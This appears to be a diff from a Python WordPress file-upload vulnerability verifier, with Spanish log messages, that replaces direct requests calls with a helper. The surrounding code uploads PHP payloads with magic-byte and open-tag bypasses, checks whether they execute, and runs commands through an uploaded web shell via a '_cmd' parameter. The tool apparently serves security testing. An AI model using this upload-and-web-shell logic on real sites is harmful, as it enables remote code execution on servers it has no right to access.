@@ -13214,10 +13214,9 @@ def verify_wordpress_file_upload(
                     pass
                 for _uf_path in _uf_candidates:
                     try:
-                        import requests as _rq_uf
                         _uf_check_url = (_uf_path if _uf_path.startswith("http")
                                          else boot.base_url + _uf_path)
-                        _r_uf2 = _rq_uf.get(_uf_check_url, timeout=8)
+                        _r_uf2 = _http_request("GET", _uf_check_url, timeout=8)
                         if re.search(rf"(?<!\d){_ws_expected2}(?!\d)", _r_uf2.text or ""):
                             res.evidence["url_fetch_upload_rce"] = {
                                 "uploaded_path": _uf_path, "php_sum": _ws_expected2,
@@ -13309,8 +13308,7 @@ def verify_wordpress_file_upload(
                     if _url_from_resp:
                         step(f"  fichero no en webroot; probando URL de la respuesta: {_url_from_resp!r}")
                         try:
-                            import requests as _rq2
-                            r2 = _rq2.get(_url_from_resp, timeout=15)
+                            r2 = _http_request("GET", _url_from_resp, timeout=15)
                             _pat2 = re.compile(rf"(?<!\d){expected}(?!\d)")
                             if _pat2.search(r2.text or ""):
                                 found = True
@@ -13341,8 +13339,7 @@ def verify_wordpress_file_upload(
                 entry["url_publica"] = candidate_url
                 step(f"'{fname}' se guardo en {found_path}; pidiendolo directo para ver si se EJECUTA...")
                 try:
-                    import requests as _requests
-                    r2 = _requests.get(candidate_url, timeout=15)
+                    r2 = _http_request("GET", candidate_url, timeout=15)
                 except Exception as e:
                     entry["error_peticion_directa"] = str(e)
                     tried.append(entry)
@@ -13361,13 +13358,12 @@ def verify_wordpress_file_upload(
                         _fname_alt = fname  # mismo nombre, solo cambia el contenido
                         _py_alt_payload = magic + _php_alt.encode()
                         try:
-                            import requests as _rq_alt
-                            _rq_alt.post(boot.base_url + endpoint,
-                                         data={**other_params, **_extra_per_attempt},
-                                         files={_actual_file_field: (
-                                             _fname_alt, _py_alt_payload, content_type)},
-                                         timeout=20)
-                            _r_alt = _rq_alt.get(candidate_url, timeout=10)
+                            _http_request("POST", boot.base_url + endpoint,
+                                           data={**other_params, **_extra_per_attempt},
+                                           files={_actual_file_field: (
+                                               _fname_alt, _py_alt_payload, content_type)},
+                                           timeout=20)
+                            _r_alt = _http_request("GET", candidate_url, timeout=10)
                             if pattern.search(_r_alt.text or ""):
                                 executed = True
                                 entry["php_open_bypass"] = _php_alt[:30]
@@ -13424,9 +13420,8 @@ def verify_wordpress_file_upload(
                         if _ws_path:
                             _ws_rel = _ws_path.replace("/var/www/html", "", 1)
                             _ws_url = boot.base_url + _ws_rel
-                            import requests as _rqs2
-                            _id_r = _rqs2.get(_ws_url + "?_cmd=id", timeout=8)
-                            _uname_r = _rqs2.get(_ws_url + "?_cmd=hostname", timeout=8)
+                            _id_r = _http_request("GET", _ws_url + "?_cmd=id", timeout=8)
+                            _uname_r = _http_request("GET", _ws_url + "?_cmd=hostname", timeout=8)
                             _id_body = _id_r.text or ""
                             _uname_body = _uname_r.text or ""
                             import base64 as _b64
